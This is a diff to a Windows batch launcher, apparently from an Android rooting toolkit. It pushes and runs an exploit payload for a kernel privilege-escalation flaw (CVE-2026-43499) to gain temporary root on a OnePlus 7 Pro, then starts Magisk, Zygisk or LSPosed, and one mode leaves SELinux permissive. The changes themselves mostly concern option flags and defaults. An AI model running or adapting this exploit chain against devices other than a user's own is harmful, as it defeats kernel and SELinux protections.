@@ -3,15 +3,18 @@ rem Temporary root on OnePlus 7 Pro (GM1910, 4.14.190-perf+ / SM8150)
 rem via CVE-2026-43499 (PI-futex proxy-lock rollback) + sigreturn vregs
 rem overlay + parked select() fops table, then a cred rewrite.
 rem
-rem   run-root.bat                    root the injected helper (self)
+rem   run-root.bat                    root + Magisk + Zygisk (auto-detect)
 rem   run-root.bat -r <package>       launch an app and root its process
-rem   run-root.bat -m                 start Magisk's daemon (session root)
+rem   run-root.bat -m                 Magisk only (no Zygisk)
+rem   run-root.bat -z                 force Zygisk (skip the provider check)
+rem   run-root.bat -lsp               force LSPosed recovery (implies -z)
+rem   run-root.bat -n                 exploit only (no Magisk)
 rem   run-root.bat -s <serial>        choose a device
 rem   run-root.bat -k                 keep the pushed payload
 rem   run-root.bat -h                 help
 rem
-rem Self mode and Magisk mode (-m) end with SELinux Enforcing. App mode (-r)
-rem is permissive while in use. A reboot clears the session.
+rem Root and Magisk modes end with SELinux Enforcing. App mode (-r) is
+rem permissive while in use. A reboot clears the session.
 setlocal EnableExtensions EnableDelayedExpansion
 set "ROOT=%~dp0"
 set "DEV_TMP=/data/local/tmp"
@@ -21,8 +24,10 @@ set "MAGISK_BIN=%ROOT%artifacts\magisk\magisk"
 set "SERIAL="
 set "KEEP=0"
 set "ROOT_APP="
-set "MAGISK=0"
-set "ZYG=0"
+set "MAGISK=1"
+set "ZYG=1"
+set "FORCE_Z=0"
+set "FORCE_LSP=0"
 
 :parse
 if "%~1"=="" goto ready
@@ -30,10 +35,14 @@ if /i "%~1"=="-s" goto arg_serial
 if /i "%~1"=="--serial" goto arg_serial
 if /i "%~1"=="-r" goto arg_app
 if /i "%~1"=="--root-app" goto arg_app
-if /i "%~1"=="-m" (set "MAGISK=1" & shift & goto parse)
-if /i "%~1"=="--magisk" (set "MAGISK=1" & shift & goto parse)
-if /i "%~1"=="-z" (set "ZYG=1" & shift & goto parse)
-if /i "%~1"=="--zygisk" (set "ZYG=1" & shift & goto parse)
+if /i "%~1"=="-m" (set "MAGISK=1" & set "ZYG=0" & shift & goto parse)
+if /i "%~1"=="--magisk" (set "MAGISK=1" & set "ZYG=0" & shift & goto parse)
+if /i "%~1"=="-z" (set "MAGISK=1" & set "ZYG=1" & set "FORCE_Z=1" & shift & goto parse)
+if /i "%~1"=="--zygisk" (set "MAGISK=1" & set "ZYG=1" & set "FORCE_Z=1" & shift & goto parse)
+if /i "%~1"=="-lsp" (set "MAGISK=1" & set "ZYG=1" & set "FORCE_LSP=1" & shift & goto parse)
+if /i "%~1"=="--lsposed" (set "MAGISK=1" & set "ZYG=1" & set "FORCE_LSP=1" & shift & goto parse)
+if /i "%~1"=="-n" (set "MAGISK=0" & set "ZYG=0" & shift & goto parse)
+if /i "%~1"=="--self" (set "MAGISK=0" & set "ZYG=0" & shift & goto parse)
 if /i "%~1"=="-k" (set "KEEP=1" & shift & goto parse)
 if /i "%~1"=="--keep" (set "KEEP=1" & shift & goto parse)
 if /i "%~1"=="-h" goto usage
@@ -103,8 +112,8 @@ if errorlevel 1 (
     exit /b 1
 )
 
-if "%MAGISK%"=="1" goto run_magisk
 if not "%ROOT_APP%"=="" goto run_app
+if "%MAGISK%"=="1" goto run_magisk
 
 echo ==^> run exploit ^(about a minute; temporary root^)
 %ADB% shell "cd %DEV_TMP% && LD_PRELOAD=./%PAYLOAD_NAME% id" > "%TEMP%\lspriv_out.txt" 2>&1
@@ -148,7 +157,7 @@ echo ==^> activate magisk ^(tmpfs + policy + Enforcing; about a minute^)
 if "%ZYG%"=="1" (
     %ADB% push "%ROOT%scripts\device\magisk-zygisk.sh" "%DEV_TMP%/magisk-zygisk.sh" >nul
     echo ==^> activate zygisk ^(generic: sepolicy + boot stages + zygote restart^)
-    %ADB% shell "/debug_ramdisk/magisk su -c \"sh %DEV_TMP%/magisk-zygisk.sh\""
+    %ADB% shell "/debug_ramdisk/magisk su -c \"FORCE_Z=%FORCE_Z% FORCE_LSP=%FORCE_LSP% sh %DEV_TMP%/magisk-zygisk.sh\""
 )
 echo ==^> verify
 %ADB% shell "/debug_ramdisk/magisk -v"
@@ -235,12 +244,15 @@ exit /b 0
 echo Usage: run-root.bat [options]
 echo.
 echo   -r, --root-app ^<pkg^>  launch the app and root its process (permissive)
-echo   -m, --magisk          start Magisk's daemon (session root, ends Enforcing)
-echo   -z, --zygisk          activate Zygisk after -m (generic)
+echo   -m, --magisk          Magisk only (session root, ends Enforcing)
+echo   -z, --zygisk          force Zygisk (skip the provider check)
+echo   -lsp, --lsposed       force LSPosed recovery (implies -z)
+echo   -n, --self            exploit only (no Magisk)
 echo   -s, --serial ^<SN^>     adb serial (needed when several devices are attached)
 echo   -k, --keep            keep the pushed payload on the device
 echo   -h, --help            this help
 echo.
-echo Self mode and Magisk mode end with Enforcing; app mode is permissive.
+echo No options: root + Magisk + Zygisk (auto-detect).
+echo Root and Magisk modes end with Enforcing; app mode is permissive.
 echo A reboot clears everything.
 exit /b 0
